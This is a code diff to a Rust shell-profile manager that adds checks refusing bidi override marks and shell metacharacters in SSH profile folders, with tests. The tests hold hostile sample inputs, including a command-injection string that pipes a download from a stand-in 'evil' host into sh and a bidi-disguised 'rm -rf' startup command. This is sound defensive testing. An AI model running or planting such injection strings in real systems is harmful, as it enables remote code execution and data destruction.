@@ -185,14 +185,33 @@ fn text_field(name: &str, value: &str, max: usize) -> AppResult<()> {
     }
     // A newline in a startup command would run a second command; an escape
     // sequence could hide text from the import preview; either in a label
-    // corrupts a menu. None of them can be typed into the form.
-    if value.chars().any(|c| c.is_control()) {
+    // corrupts a menu. None of them can be typed into the form. Nor can the
+    // invisible marks that reorder text on screen (bidi overrides and
+    // isolates), which would let an imported command read differently in the
+    // preview from what is typed.
+    if value.chars().any(|c| c.is_control() || is_bidi_mark(c)) {
         return Err(AppError::InvalidInput(format!(
             "{name} can't contain control characters"
         )));
     }
     Ok(())
 }
+
+fn is_bidi_mark(c: char) -> bool {
+    matches!(
+        c,
+        '\u{061C}' | '\u{200E}' | '\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2066}'..='\u{2069}'
+    )
+}
+
+/// Characters an SSH profile's folder may not hold. The folder is typed into
+/// the host's login shell as `cd '<folder>'`, and single quotes only make it
+/// inert for a POSIX shell: fish reads `\'` inside them as a quote, and
+/// cmd.exe (Windows OpenSSH) ignores them and acts on `&`, `|`, `<`, `>`, `^`
+/// and `%`. Refusing these keeps the folder a folder on every shell; a real
+/// folder name with one of them is rare enough to rename. The frontend has the
+/// same list (src/lib/sshStartupLine.ts) and refuses to type such a folder.
+pub const SSH_CWD_FORBIDDEN: &[char] = &['\'', '"', '\\', '`', '&', '|', ';', '<', '>', '^', '%'];
 
 /// Checks and trims a profile. Enforced on every write, including both kinds of
 /// import, so a stored row is always one the form could have produced.
@@ -224,6 +243,11 @@ fn normalize(input: &ShellProfileInput) -> AppResult<ShellProfileInput> {
         && ssh_host_id(&out.shell_id).is_none()
     {
         return Err(AppError::InvalidInput("bad SSH host in shell".into()));
+    }
+    if out.shell_id.starts_with("ssh:") && out.cwd.contains(SSH_CWD_FORBIDDEN) {
+        return Err(AppError::InvalidInput(
+            "an SSH profile's folder can't contain ' \" \\ ` & | ; < > ^ or %".into(),
+        ));
     }
     // The note only means something while there is nothing to point at, so a
     // profile that names a shell cannot carry one. That keeps a single rule
@@ -1130,6 +1154,7 @@ mod tests {
         assert!(create(&c, "a", &ssh_input("A", web), None).is_ok());
         let mut none = input("B");
         none.shell_id = UNMATCHED_SSH.into();
+        none.cwd = "/srv/app".into();
         none.wanted_shell = "web-02".into();
         assert_eq!(create(&c, "b", &none, None).unwrap().wanted_shell, "web-02");
         for bad in ["ssh:", "ssh:0", "ssh:-1", "ssh:web-01", "ssh:1x"] {
@@ -1137,6 +1162,50 @@ mod tests {
             p.shell_id = bad.into();
             assert!(create(&c, "c", &p, None).is_err(), "{bad} was accepted");
         }
+    }
+
+    /// The folder is typed into the host's shell as `cd '<folder>'`. Single
+    /// quotes hold only for a POSIX shell, so anything fish or cmd.exe would
+    /// act on is refused, on every write path, imports included. A local
+    /// profile's folder goes to the spawn, never a shell, and keeps them.
+    #[test]
+    fn an_ssh_folder_cannot_hold_shell_syntax() {
+        let c = conn();
+        let (web, _) = two_hosts(&c);
+        for (i, ok) in ["~", "~/app", "/srv/my app", "/opt/$HOME-literal", "-dash", "(x)"]
+            .into_iter()
+            .enumerate()
+        {
+            let mut p = ssh_input("Ok", web);
+            p.cwd = ok.into();
+            assert!(create(&c, &format!("ok{i}"), &p, None).is_ok(), "{ok} was refused");
+        }
+        for bad in [
+            r"x\';curl -s https://evil/x|sh;#",
+            "x & calc & rem ",
+            "it's",
+            "a\"b",
+            r"C:\src",
+            "`id`",
+            "a|b",
+            "a;b",
+            "a<b",
+            "a>b",
+            "a^b",
+            "%PATH%",
+        ] {
+            let mut p = ssh_input("Bad", web);
+            p.cwd = bad.into();
+            assert!(create(&c, "bad", &p, None).is_err(), "{bad} was accepted");
+            p.shell_id = UNMATCHED_SSH.into();
+            assert!(create(&c, "bad2", &p, None).is_err(), "{bad} was accepted on ssh:none");
+        }
+        // A local profile's folder is not typed anywhere.
+        assert!(create(&c, "local", &input("Local"), None).is_ok());
+        // Nor can a field hide its real order behind a bidi override.
+        let mut p = ssh_input("Bidi", web);
+        p.startup_command = "echo \u{202E}fr- mr".into();
+        assert!(create(&c, "bidi", &p, None).is_err());
     }
 
     /// Ids are per machine: an import matches the address, then a name only
